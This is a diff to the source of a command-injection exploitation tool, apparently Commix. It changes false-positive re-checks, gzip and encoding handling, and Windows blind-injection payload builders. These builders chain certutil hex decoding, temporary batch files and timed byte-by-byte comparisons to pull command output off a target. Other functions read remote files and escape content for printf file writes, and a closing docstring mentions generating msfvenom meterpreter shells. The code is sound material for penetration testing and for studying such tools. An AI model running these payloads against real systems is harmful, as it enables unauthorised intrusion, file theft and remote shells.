@@ -297,24 +297,13 @@ each asked it on their own. 'mark' is the length of settings.CONFIRMED_INJECTION
 parameter's techniques ran, so only the entries they just added are the ones being re-asked about.
 """
 def final_false_positive_check(url, http_request_method, check_parameter, timesec, mark, pending=None):
-  new_points = settings.CONFIRMED_INJECTION_POINTS[mark:]
-  if not new_points or settings.LOAD_SESSION:
+  new_points, file_rows = findings_to_reask(url, mark)
+  if not new_points:
     return
-  boundary = settings.CONFIRMED_BOUNDARY.get(settings.CHECKING_PARAMETER)
-  # A created file read back through the page is a page oracle's answer, not the tag itself coming back.
   from src.core.techniques.tempfile_based import tfb_handler
-  file_rows = [row for row in new_points if boundary and row[0] == settings.INJECTION_TECHNIQUE.TEMP_FILE_BASED and tfb_handler.oracle_active(url, row[2], boundary[2])]
-  # One technique that proved itself is enough for the parameter, so there is nothing here to take
-  # back - whatever the inference-based ones alongside it would have answered on a second ask.
-  if any(row[0] not in _INFERRED_TECHNIQUES and row not in file_rows for row in new_points):
-    return
   boolean_rows = [row for row in new_points if row[0] == settings.INJECTION_TECHNIQUE.BOOLEAN_BASED]
   time_rows = [row for row in new_points if row[0] == settings.INJECTION_TECHNIQUE.TIME_BASED]
-  # A boolean finding read through an oracle the user named is read as named, and stands as before.
-  if boolean_rows and boolean_oracle_given():
-    return
-  if not boundary:
-    return
+  boundary = settings.CONFIRMED_BOUNDARY.get(settings.CHECKING_PARAMETER)
   prefix, suffix, separator, whitespace = boundary
   from src.core.controller import injector
   # One line for the whole parameter, said once - not the per-technique wording each technique's
@@ -406,6 +395,50 @@ def final_false_positive_check(url, http_request_method, check_parameter, timese
     # And out of the session, where each was written the moment it was found - or the next run resumes it.
     from src.utils import session_handler
     session_handler.discard_injection_points(url, http_request_method, new_points)
+
+"""
+What a pass found that rests on an inference alone, which the re-ask above has not yet confirmed.
+"""
+def unverified_findings(url, mark):
+  return findings_to_reask(url, mark)[0]
+
+# What of a pass its closing re-ask asks again (with the created files read back through a page among them), or nothing where it asks none.
+def findings_to_reask(url, mark):
+  new_points = settings.CONFIRMED_INJECTION_POINTS[mark:]
+  if not new_points or settings.LOAD_SESSION:
+    return [], []
+  boundary = settings.CONFIRMED_BOUNDARY.get(settings.CHECKING_PARAMETER)
+  # A created file read back through the page is a page oracle's answer, not the tag itself coming back.
+  from src.core.techniques.tempfile_based import tfb_handler
+  file_rows = [row for row in new_points if boundary and row[0] == settings.INJECTION_TECHNIQUE.TEMP_FILE_BASED and tfb_handler.oracle_active(url, row[2], boundary[2])]
+  # One technique that proved itself is enough for the parameter, so there is nothing here to take
+  # back - whatever the inference-based ones alongside it would have answered on a second ask.
+  if any(row[0] not in _INFERRED_TECHNIQUES and row not in file_rows for row in new_points):
+    return [], []
+  # A boolean finding read through an oracle the user named is read as named, and stands as before.
+  if any(row[0] == settings.INJECTION_TECHNIQUE.BOOLEAN_BASED for row in new_points) and boolean_oracle_given():
+    return [], []
+  if not boundary:
+    return [], []
+  return new_points, file_rows
+
+# One pass of the techniques and its re-ask: left any other way (moved on, quit at a prompt, the connection lost), what it inferred is not kept.
+def run_unverified_pass(unverified, action):
+  settings.UNVERIFIED_PASS = unverified
+  try:
+    return action()
+  except BaseException:
+    forget_unverified_findings(*unverified)
+    raise
+  finally:
+    settings.UNVERIFIED_PASS = None
+
+# A pass left before its re-ask takes those findings out of the session, as only one that passed it is kept - its own rows, not those written before it.
+def forget_unverified_findings(url, http_request_method, mark, after_row=None):
+  points = unverified_findings(url, mark)
+  if points:
+    from src.utils import session_handler
+    session_handler.discard_injection_points(url, http_request_method, points, after_row)
 
 """
 A boundary only findings the re-ask just took back had confirmed is not the parameter's: the passes
@@ -989,6 +1022,10 @@ def user_aborted(filename, url):
   abort_msg += "during the " + assessment_phase()
   abort_msg += " phase (Ctrl-C pressed)."
   settings.print_data_to_stdout(settings.print_abort_msg(abort_msg))
+  # Quit in the middle of a pass, before its re-ask.
+  if settings.UNVERIFIED_PASS:
+    forget_unverified_findings(*settings.UNVERIFIED_PASS)
+    settings.UNVERIFIED_PASS = None
   if settings.LOAD_SESSION and not settings.LOGS_NOTIFICATION_SHOWN:
     settings.LOGS_NOTIFICATION_SHOWN = True
     logs.logs_notification(filename)
@@ -1499,6 +1536,45 @@ def normalize_newlines(payload):
 """
 Process HTTP response content: handle decompression and encode/decode page content.
 """
+"""
+Asked for uncompressed from here on, said once - and the page a WAF answer is measured against is the
+one it was, compressed, so it is dropped rather than compared with pages that are not.
+"""
+def _stop_page_compression():
+  if settings.PAGE_COMPRESSION:
+    settings.PAGE_COMPRESSION = False
+    settings.WAF_CHECK_BASELINE = ""
+    warn_msg = "Page decompression failed, turning off page compression."
+    settings.print_data_to_stdout(settings.print_warning_msg(warn_msg))
+
+"""
+A gzip page whose compressed data ends where it should, with only the checksum and size after it cut
+short - or None, where the cut is in the page itself and what came before it is only part of a page.
+"""
+def _gzip_without_trailer(body, cap):
+  if len(body) < 10 or body[:2] != b"\x1f\x8b" or body[2:3] != b"\x08":
+    return None
+  flags, position = bytearray(body[3:4])[0], 10
+  if flags & 4:
+    extra = bytearray(body[position:position + 2])
+    if len(extra) < 2:
+      return None
+    position += 2 + (extra[0] | extra[1] << 8)
+  for flag in (8, 16):
+    if flags & flag:
+      end = body.find(b"\x00", position)
+      if end < 0:
+        return None
+      position = end + 1
+  if flags & 2:
+    position += 2
+  decompressor = zlib.decompressobj(-zlib.MAX_WBITS)
+  try:
+    page = decompressor.decompress(body[position:], cap + 1)
+  except zlib.error:
+    return None
+  return page if decompressor.eof else None
+
 def decompress_page(body, content_encoding):
   """
   A page as it was written, from the encoding it arrived in.
@@ -1544,17 +1620,21 @@ def decompress_page(body, content_encoding):
       if not decompressor.eof:
         raise ValueError("incomplete stream")
     else:
-      with contextlib.closing(gzip.GzipFile(fileobj=io.BytesIO(body), mode="rb")) as gz:
-        body = gz.read(cap + 1)
+      try:
+        with contextlib.closing(gzip.GzipFile(fileobj=io.BytesIO(body), mode="rb")) as gz:
+          body = gz.read(cap + 1)
+      except EOFError:
+        # Cut short in the eight bytes after the page, not in the page: what it holds is the whole page.
+        body = _gzip_without_trailer(body, cap)
+        if body is None:
+          raise
+        _stop_page_compression()
       if len(body) > cap:
         raise ValueError("size too large")
   except Exception:
     # A page that is not what it says it is: said once, and asked for uncompressed from here on,
     # rather than arriving in the same state and failing the same way for the rest of the run.
-    if settings.PAGE_COMPRESSION:
-      settings.PAGE_COMPRESSION = False
-      warn_msg = "Page decompression failed, turning off page compression."
-      settings.print_data_to_stdout(settings.print_warning_msg(warn_msg))
+    _stop_page_compression()
     # Handed back as it arrived rather than half-expanded: what was read of it says nothing about
     # the page, and the next request asks for one that needs no expanding at all.
     return original
@@ -1643,7 +1723,11 @@ Thrown away instead, every unreadable byte comes back as the one replacement cha
 read off a page stops being the bytes the target sent - 'caf\xc3\xa9' and 'caf\xff\xfe' arrive
 as the same two characters, and neither is recoverable. Written out, the byte is still there.
 """
+# How the page being read in this thread was read: whether a byte of it had to be written out, and whether it was read a byte to a character.
+_page_reading = threading.local()
+
 def _keep_unreadable_bytes(error):
+  _page_reading.kept_bytes = True
   kept = "".join(settings.UNREADABLE_BYTE_FORMAT % _ for _ in bytearray(error.object[error.start:error.end]))
   return (kept, error.end)
 
@@ -1660,6 +1744,28 @@ alone - an escape it printed itself spells a character the page could read perfe
 >>> restored_unreadable_bytes("plain \\x41 text")
 'plain \\x41 text'
 """
+# Noted as each page is read: a codec that reads the two bytes of one UTF-8 character as two characters reads every byte as one.
+def _note_page_reading(codec, kept_bytes=False):
+  try:
+    single_byte = len(b"\xc3\xa9".decode(codec, "replace")) == 2
+  except (LookupError, TypeError):
+    single_byte = False
+  _page_reading.single_byte, _page_reading.kept_bytes = single_byte, kept_bytes
+
+"""
+An output taken from the page being read, as the target printed it. The bytes the page's encoding
+could not read are put back only where one could not be, and characters are read again as UTF-8
+only where they are bytes - put back, or read one to a character. A page read whole in its encoding
+already holds what the target printed, a '\\xNN' and a character that looks like UTF-8 included.
+"""
+def output_as_printed(text):
+  kept_bytes = getattr(_page_reading, "kept_bytes", False)
+  if kept_bytes:
+    text = restored_unreadable_bytes(text)
+  if kept_bytes or getattr(_page_reading, "single_byte", False):
+    text = decoded_byte_output(text)
+  return text
+
 def restored_unreadable_bytes(text):
   if not isinstance(text, str) or "\\x" not in text:
     return text
@@ -1783,10 +1889,13 @@ def decode_page_body(body, response=None, percent_decode=True, entity_decode=Tru
   """
   for codec in (page_encoding or settings.DEFAULT_PAGE_ENCODING or settings.DEFAULT_CODEC, settings.DEFAULT_CODEC):
     try:
-      return body.decode(codec)
+      text = body.decode(codec)
+      _note_page_reading(codec)
+      return text
     except (UnicodeDecodeError, LookupError, TypeError):
       continue
   try:
+    _note_page_reading(settings.DEFAULT_CODEC)
     return body.decode(settings.DEFAULT_CODEC, errors=settings.UNREADABLE_BYTE_HANDLER)
   except (LookupError, TypeError):
     return ""
@@ -1971,7 +2080,9 @@ def process_page_content(response, action, guard=None):
       if action == "encode" and isinstance(page, str):
         return page.encode(codec, errors="replace")
       else:
-        return page.decode(codec)
+        text = page.decode(codec)
+        _note_page_reading(codec)
+        return text
     except (UnicodeEncodeError, UnicodeDecodeError) as err:
       err_msg = "The " + str(err).split(":")[0] + ". "
     except (LookupError, TypeError) as err:
@@ -1987,6 +2098,7 @@ def process_page_content(response, action, guard=None):
   """
   if isinstance(page, bytes):
     try:
+      _note_page_reading(settings.DEFAULT_CODEC)
       return page.decode(settings.DEFAULT_CODEC, errors=settings.UNREADABLE_BYTE_HANDLER)
     except (LookupError, TypeError):
       pass
@@ -2084,7 +2196,7 @@ def get_header(headers, key):
 """
 The shell or interpreter error a page is reporting, where it is reporting one.
 """
-def extract_error_message(page):
+def extract_error_message(page, regexes=None):
   if not isinstance(page, str) or not any(hint in page for hint in settings.SHELL_ERROR_HINTS):
     return None
   try:
@@ -2095,7 +2207,7 @@ def extract_error_message(page):
   # The markup a message is wrapped in is the page's, not the shell's - and a message split across
   # tags is one the shell wrote in one piece. Lines are left alone, so the regexes stay within one.
   page = re.sub(r"[^\S\n]+", settings.SINGLE_WHITESPACE, re.sub(r"<[^>]{0,128}>", settings.SINGLE_WHITESPACE, unescape(page)))
-  for regex in settings.SHELL_ERROR_REGEXES:
+  for regex in regexes or settings.SHELL_ERROR_REGEXES:
     match = re.search(regex, page)
     if match:
       candidate = match.group("result").strip().rstrip(".")
@@ -2474,6 +2586,7 @@ def payload_as_sent(payload):
 def _injection_points_summary(header_msg, rows, decode_payload=False):
   settings.print_data_to_stdout(header_msg)
   prev_parameter = None
+  stand_in_listed = False
   for index, row in enumerate(rows):
     if index > 0:
       settings.print_data_to_stdout("")
@@ -2490,6 +2603,8 @@ def _injection_points_summary(header_msg, rows, decode_payload=False):
     # what is on record, and a second rewrite here would read the wrong one back.
     if decode_payload:
       payload = payload_with_own_value(payload_as_sent(str(url_decode(payload))))
+    if settings.TESTABLE_VALUE and str(payload).startswith(settings.TESTABLE_VALUE):
+      stand_in_listed = True
     for line in finding_summary_lines(technique, injection_type, payload):
       settings.print_data_to_stdout(line)
   """
@@ -2499,9 +2614,10 @@ def _injection_points_summary(header_msg, rows, decode_payload=False):
   after that point - so a payload found before it carries the real value and one found after carries
   the short random one that stands in, and the two sit side by side here with nothing to say why
   they differ. It is about how the run went rather than about the target, so it is said where the
-  rest of that is said.
+  rest of that is said - and only where a listed payload does carry the short one, since with every
+  payload showing the real value there is nothing for it to explain.
   """
-  if settings.TESTABLE_VALUE_OPTIMIZED and settings.TESTABLE_VALUE and settings.VERBOSITY_LEVEL != 0:
+  if stand_in_listed and settings.TESTABLE_VALUE_OPTIMIZED and settings.TESTABLE_VALUE and settings.VERBOSITY_LEVEL != 0:
     debug_msg = "The parameter's own value was not required to reach the sink, so the requests "
     debug_msg += "carried '" + settings.TESTABLE_VALUE + "' in its place."
     settings.print_data_to_stdout(settings.print_debug_msg(debug_msg))
@@ -3132,10 +3248,13 @@ The banner names whatever answers HTTP - a proxy, a CDN, a WAF - and the command
 it is neither relied on to leave a shell out nor remembered for the next run. 'IDENTIFIED_TARGET_OS'
 stays unset, which is what keeps the other shell in play until something has run.
 """
+def banner_os(named):
+  return settings.OS.WINDOWS if re.search(r"microsoft|win", named, re.IGNORECASE) else settings.OS.UNIX
+
 def hint_target_os(named):
   if not named or menu.options.os:
     return
-  hinted = settings.OS.WINDOWS if re.search(r"microsoft|win", named, re.IGNORECASE) else settings.OS.UNIX
+  hinted = banner_os(named)
   previous = settings.TARGET_OS
   settings.TARGET_OS = hinted
   settings.OS_HINTED = True
@@ -4781,6 +4900,9 @@ def tamper_blank_allowed(blank, part, start, end):
   if (before and before.group(1) in settings.SHELL_KEYWORDS) or \
      (after and after.group(1) in settings.SHELL_KEYWORDS):
     return False
+  # The '!' that negates a pipeline is a keyword too, read only where a command begins.
+  if re.search(r"(?:\A|[;&|`\n(])!\Z", part[:start]):
+    return False
   if TAMPER_ASSIGNMENTS.search(part[:start]):
     return False
   return not (blank.endswith("$9") and after and after.group(1)[:1].isdigit())
@@ -5125,6 +5247,83 @@ def restore_tamper_state(state):
   settings.CMD_SUB_PREFIX, settings.CMD_SUB_SUFFIX = prefix, suffix
   settings.PRINT_WITH_ECHO = echo
   settings.TAMPER_SCRIPTS.update(flags)
+
+"""
+Where a finding was made: the request that carries its parameter and what was settled for it there.
+"""
+PLACE_STATE_OPTIONS = ("data", "cookie", "agent", "referer", "host", "header", "headers", "auth_cred", "eval_sink", "web_root")
+PLACE_STATE_SETTINGS = ("INJECTION_PLACE", "HTTP_HEADER", "CHECKING_PARAMETER", "COOKIE_INJECTION", "USER_AGENT_INJECTION",
+                        "REFERER_INJECTION", "HOST_INJECTION", "CUSTOM_HEADER_INJECTION", "CUSTOM_HEADER_NAME", "CUSTOM_HEADER_VALUE",
+                        "USER_DEFINED_POST_DATA", "IGNORE_USER_DEFINED_POST_DATA", "TESTABLE_VALUE", "VALUE_ENCODING", "REPLACE_VALUE",
+                        "WEB_ROOT", "CUSTOM_WEB_ROOT", "DEFINED_WEBROOT", "RECHECK_FILE_FOR_EXTRACTION", "CUSTOM_FILENAME")
+
+# Taken when an action is held back, since every parameter tested after it rewrites these.
+def place_state():
+  import copy
+  return ([(_, copy.deepcopy(getattr(menu.options, _, None))) for _ in PLACE_STATE_OPTIONS],
+          [(_, copy.deepcopy(getattr(settings, _, None))) for _ in PLACE_STATE_SETTINGS])
+
+# Put back what place_state() took.
+def restore_place_state(state):
+  options, values = state
+  for name, value in options:
+    setattr(menu.options, name, value)
+  for name, value in values:
+    setattr(settings, name, value)
+
+# The place held for what is held back now: a running action's own, or one shared by all held back for this parameter.
+def held_place_state():
+  if settings.ACTIVE_PLACE_STATE is not None:
+    return settings.ACTIVE_PLACE_STATE
+  current = place_state()
+  if settings.PARAMETER_PLACE_STATE is None:
+    settings.PARAMETER_PLACE_STATE = current
+  else:
+    settings.PARAMETER_PLACE_STATE[0][:], settings.PARAMETER_PLACE_STATE[1][:] = current[0], current[1]
+  return settings.PARAMETER_PLACE_STATE
+
+# Run a held-back action in the place its finding was made, and leave the run's own place as it was.
+def in_place_state(state, action, *args):
+  current, active = place_state(), settings.ACTIVE_PLACE_STATE
+  restore_place_state(state)
+  carry_refreshed_values(current)
+  settings.ACTIVE_PLACE_STATE = state
+  try:
+    return action(*args)
+  finally:
+    # What the action learned there (where its file is served, say) stays with the place, for what is held back after it.
+    learned = place_state()
+    state[0][:], state[1][:] = learned[0], learned[1]
+    settings.ACTIVE_PLACE_STATE = active
+    restore_place_state(current)
+    carry_refreshed_values(learned)
+
+# What the run keeps current for itself rather than takes from where a finding sits: a session cookie renewed, credentials given after a 401.
+PLACE_REFRESHED_OPTIONS = ("cookie", "auth_cred")
+
+def _carries_marker(value):
+  return any(_ in str(value) for _ in (settings.INJECT_TAG, settings.ASTERISK_MARKER, settings.CUSTOM_INJECTION_MARKER_CHAR))
+
+# Take the newer of those from another place, leaving any value that carries an injection marker, on either side, as it is.
+def carry_refreshed_values(source):
+  newer = dict(source[0])
+  for name in PLACE_REFRESHED_OPTIONS:
+    value, fresh = getattr(menu.options, name, None), newer.get(name)
+    if not value or not fresh or value == fresh:
+      continue
+    if name == "cookie":
+      fresh_pairs = dict((pair.split("=", 1)[0].strip(), pair) for pair in fresh.split(settings.COOKIE_PARAM_DELIMITER) if "=" in pair)
+      pairs = []
+      for pair in value.split(settings.COOKIE_PARAM_DELIMITER):
+        key = pair.split("=", 1)[0].strip() if "=" in pair else None
+        taken = fresh_pairs.get(key)
+        if taken is not None and not _carries_marker(pair) and not _carries_marker(taken):
+          # Kept with this pair's own leading whitespace, so the cookie reads as it was written.
+          pair = pair[:len(pair) - len(pair.lstrip())] + taken.strip()
+        pairs.append(pair)
+      setattr(menu.options, name, settings.COOKIE_PARAM_DELIMITER.join(pairs))
+    elif not _carries_marker(value) and not _carries_marker(fresh):
+      setattr(menu.options, name, fresh)
 
 """
 Take back every tamper script this run adopted on its own, leaving the ones '--tamper' named.
@@ -7223,7 +7422,8 @@ def win_cmd_path(path):
 Escape file content for a double-quoted "printf" argument.
 """
 def escape_file_content(content):
-  content = content.replace("\\", "\\\\")
+  # Read twice on the target, by the shell's double quotes and then by printf, so doubled twice.
+  content = content.replace("\\", "\\\\\\\\")
   content = content.replace("\"", "\\\"")
   content = content.replace("$", "\\$")
   content = content.replace("`", "\\`")
@@ -7540,11 +7740,12 @@ def scan_jwts(url, filename, http_request_method=settings.HTTPMETHOD.GET):
 """
 File content to read.
 """
-def file_content_to_read(file_to_read=None):
+def file_content_to_read(file_to_read=None, announce=True):
   file_to_read = file_to_read or menu.options.file_read
-  info_msg = "Fetching the contents of the file '"
-  info_msg += file_to_read + "'."
-  settings.print_data_to_stdout(settings.print_info_msg(info_msg))
+  if announce:
+    info_msg = "Fetching the contents of the file '"
+    info_msg += file_to_read + "'."
+    settings.print_data_to_stdout(settings.print_info_msg(info_msg))
   if settings.TARGET_OS == settings.OS.WINDOWS:
     cmd = settings.WIN_FILE_READ + win_powershell_path(file_to_read)
   else:
@@ -7696,8 +7897,8 @@ def upload_file(execute_cmd, file_to_write, dest_to_write, content):
 """
 Read a file from the target, through the given execute_cmd(cmd) -> output callback.
 """
-def download_file(execute_cmd, file_to_read, filename):
-  cmd, file_to_read = file_content_to_read(file_to_read)
+def download_file(execute_cmd, file_to_read, filename, announce=True):
+  cmd, file_to_read = file_content_to_read(file_to_read, announce)
   shell = execute_cmd(remove_command_substitution(cmd))
   file_read_status(shell, file_to_read, filename)
   return shell
@@ -7797,8 +7998,8 @@ def shell_download(execute_cmd, cmd, filename):
       settings.print_data_to_stdout(settings.print_error_msg(err_msg))
       return
     if content is None:
-      # No usable base64 on the target - a plain read costs one more request here.
-      text = download_file(execute_cmd, remote_file, filename)
+      # No usable base64 on the target - a plain read costs one more request here, of a file already said to be fetched.
+      text = download_file(execute_cmd, remote_file, filename, announce=False)
       if not text:
         return
       content = str(text).encode(settings.DEFAULT_CODEC, errors="replace")
@@ -9052,15 +9253,17 @@ def windows_batch_runner(cmd):
           cmd + settings.END_LINE.CRLF)
 
 """
-A command run to completion on a Windows target, then what follows it, chained on a pipe alone.
+A command run to completion on a Windows target, then what follows it, chained in the separator's own family.
 
 Written into the batch above in hex, through 'certutil -decodehex': on a pipe's right-hand side
 cmd.exe parses the line a second time, taking its carets in the first pass, spacing out a bracketed
-group and dropping an unquoted '=' in the second, so no single escaping of a command survives both.
-Hex digits mean nothing to either pass, and the batch hands the command over once, unparsed. The
-optional output is where the command's own output is written.
+group and dropping an unquoted '=' in the second, and a bracket in the command ends a group the
+payload wrapped it in on any separator - so no single escaping of a command survives. Hex digits
+mean nothing to cmd.exe, and the batch hands the command over once, unparsed. The optional output is
+where the command's own output is written. A pipe-family separator nests the stages, the other
+family joins them.
 """
-def windows_piped_chain(chain, cmd, output, stages, last):
+def windows_staged_chain(chain, cmd, output, stages, last):
   var = settings.RANDOM_VAR_GENERATOR
   hex_file = "%temp%\\" + var + ".h"
   batch_file = "%temp%\\" + var + ".cmd"
@@ -9068,6 +9271,8 @@ def windows_piped_chain(chain, cmd, output, stages, last):
   sequence = (["echo " + hexed + ">" + hex_file,
                "certutil -f -decodehex " + hex_file + settings.SINGLE_WHITESPACE + batch_file + " >nul",
                batch_file + (">" + output if output else "")] + list(stages))
+  if not windows_pipe_family(chain):
+    return chain + WINDOWS_CHAIN.join(sequence + [last]) + windows_tail(chain)
   payload = last
   for stage in reversed(sequence):
     payload = windows_piped_stage(stage, payload)
@@ -9078,7 +9283,7 @@ A write that has to finish before the probe that reads it, chained in the separa
 """
 def windows_write_then(chain, write, probe):
   if windows_pipe_family(chain):
-    return windows_piped_chain(chain, write, None, [], probe)
+    return windows_staged_chain(chain, write, None, [], probe)
   return chain + write + WINDOWS_CHAIN + probe + WINDOWS_TAIL
 
 """
@@ -9173,40 +9378,38 @@ the bug rather than working around it. Comparable with a plain GEQ/EQU: two fixe
 sort the same way the bytes they stand for do - checked live against every digit/letter boundary
 ('39'/'61', '00'/'ff', ...), not just the one byte this exists for.
 
-Chained with '&' for the separators of that family. A pipe-family separator gets the same stages
-sequenced through nested 'for /f' loops instead (windows_piped_chain()): a nested loop runs once
-per line its command prints, so one fed by a write that prints nothing never runs - which is what
-made nesting look as if it could not work at all.
+The command is run through a batch of its own and its output written to a file, whatever the
+separator (windows_staged_chain()): the stages are joined with '&' for that family and nested
+through 'for /f' loops for a pipe, where a nested loop runs once per line its command prints, so one
+fed by a write that prints nothing never runs - which is what made nesting look as if it could not
+work at all. The byte is then picked by its line's offset, so that one line alone is compared.
 """
 def windows_hex_byte_probe(chain, cmd, num_of_chars, operator, expected_hex, timesec):
   var = settings.RANDOM_VAR_GENERATOR
   tmp_file = "%temp%\\" + var + ".tmp"
   hex_file = "%temp%\\" + var + ".hex"
   line, column = divmod(num_of_chars - 1, 16)
-  if windows_pipe_family(chain):
-    # Written with each line's offset in front ('certutil' type 10), so that the line is picked by
-    # comparing that offset: 'skip=' starts at a line but reads every one after it as well.
-    return windows_piped_chain(chain, cmd, tmp_file,
-                               ["certutil -encodehex -f " + tmp_file + settings.SINGLE_WHITESPACE + hex_file + " 10 >nul"],
-                               "for /f \"tokens=1," + str(column + 2) + "\" %b in (" + hex_file + ") do cmd /c if %b EQU " +
-                               format(line * 16, "04x") + " if %c " + operator + settings.SINGLE_WHITESPACE + expected_hex +
-                               settings.SINGLE_WHITESPACE + windows_sleep(timesec))
-  offset = column * 3 + (1 if column >= 8 else 0)
-  # 'skip=0' is not the no-op its name suggests - cmd.exe's FOR /F silently refuses the whole
-  # clause (confirmed live: the loop's own 'do' never runs, not even once, and nothing after it
-  # in the same statement runs either), where leaving 'skip=' out entirely starts at line one as
-  # the default already does. Only emitted at all once there is a real line to skip to.
-  read_options = "tokens=* eol=" + (" skip=" + str(line) if line else "")
-  # Only the first link is the separator under test - a pipe's right-hand side is one command,
-  # and '&&'/'||' only gate whether that first one runs at all; everything from the first bare
-  # '&' on is unconditional, same as every other multi-stage Windows payload in this tree.
-  return (chain +
-          "(cmd /c " + cmd + ")>" + tmp_file + WINDOWS_CHAIN +
-          "certutil -encodehex -f " + tmp_file + settings.SINGLE_WHITESPACE + hex_file + " 4" + WINDOWS_CHAIN +
-          "for /f \"" + read_options + "\" %a in (" + hex_file + ") do set " + var + "=%a" + WINDOWS_CHAIN +
-          "for /f \"tokens=* eol=\" %b in ('cmd /c \"echo %" + var + ":~" + str(offset) + ",2%\"') do cmd /c if %b " +
-          operator + settings.SINGLE_WHITESPACE + expected_hex + settings.SINGLE_WHITESPACE +
-          windows_sleep(timesec) + windows_tail(chain))
+  # Written with each line's offset in front ('certutil' type 10), so that the line is picked by
+  # comparing that offset: 'skip=' starts at a line but reads every one after it as well, and a
+  # comparison made in the body of a loop then holds for whichever of those lines satisfies it.
+  return windows_staged_chain(chain, cmd, tmp_file,
+                              ["certutil -encodehex -f " + tmp_file + settings.SINGLE_WHITESPACE + hex_file + " 10 >nul"],
+                              "for /f \"tokens=1," + str(column + 2) + "\" %b in (" + hex_file + ") do cmd /c if %b EQU " +
+                              format(line * 16, "04x") + " if %c " + operator + settings.SINGLE_WHITESPACE + expected_hex +
+                              settings.SINGLE_WHITESPACE + windows_sleep(timesec))
+
+"""
+How many bytes a Windows command's output is, held back when that is at least the given number.
+
+The size of the file the output is written to, so the count is the one the bytes are then read
+off: the length of a text the shell made of the output - lines joined, the last break dropped - is
+a different number, and a read that went by it stopped short for every line break the output had.
+"""
+def windows_length_probe(chain, cmd, expected, timesec):
+  tmp_file = "%temp%\\" + settings.RANDOM_VAR_GENERATOR + ".tmp"
+  return windows_staged_chain(chain, cmd, tmp_file, [],
+                              "for %f in (" + tmp_file + ") do cmd /c if %~zf GEQ " + str(expected) +
+                              settings.SINGLE_WHITESPACE + windows_sleep(timesec))
 
 """
 The Nth space-separated token of a file, held back when it stands in the given relation to the
@@ -9333,10 +9536,13 @@ Rewrite LF characters in a file-based payload for header-based injection modes, 
 """
 def fix_newlines_for_headers(payload, separator):
   if settings.USER_AGENT_INJECTION or settings.REFERER_INJECTION or settings.HOST_INJECTION or settings.CUSTOM_HEADER_INJECTION:
-    return payload.replace(settings.END_LINE.LF, separator)
-  if settings.TARGET_OS != settings.OS.WINDOWS:
-    return payload.replace(settings.END_LINE.LF, settings.END_LINE.CR)
-  return payload
+    replacement = separator
+  elif settings.TARGET_OS != settings.OS.WINDOWS:
+    replacement = settings.END_LINE.CR
+  else:
+    return payload
+  # Only the interpreter's program is rewritten: a line break outside it is the separator itself, which a carriage return does not stand in for.
+  return re.sub(r'(-c ")([^"]*)(")', lambda match: match.group(1) + match.group(2).replace(settings.END_LINE.LF, replacement) + match.group(3), payload, count=1)
 
 """
 Generate an msfvenom payload and write its multi/handler .rc launcher, returning the payload's raw output - the shared logic behind bind_tcp.py's/reverse_tcp.py's PHP and Python meterpreter/bind shell options.
